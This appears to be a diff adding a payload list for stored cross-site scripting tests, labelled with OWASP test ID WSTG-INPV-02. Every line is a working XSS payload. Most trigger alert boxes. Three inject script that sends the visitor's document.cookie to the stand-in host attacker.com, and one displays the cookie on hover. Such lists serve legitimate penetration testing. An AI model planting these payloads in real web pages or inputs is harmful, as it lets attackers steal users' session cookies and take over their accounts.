@@ -1,0 +1,11 @@
+# XSS Stored Payloads - WSTG-INPV-02
+<script>alert('StoredXSS')</script>
+<script>document.location='http://attacker.com/cookie?c='+document.cookie</script>
+<img src=x onerror=alert('StoredXSS')>
+<svg onload=alert('StoredXSS')>
+<input value="" onmouseover=alert(1)>
+<body/onload=alert('StoredXSS')>
+<iframe src="javascript:alert('StoredXSS')">
+<script>fetch('http://attacker.com/?'+btoa(document.cookie))</script>
+<script>new Image().src='http://attacker.com/log?c='+document.cookie</script>
+<a href="javascript:void(0)" onmouseover=alert(document.cookie)>Hover</a>
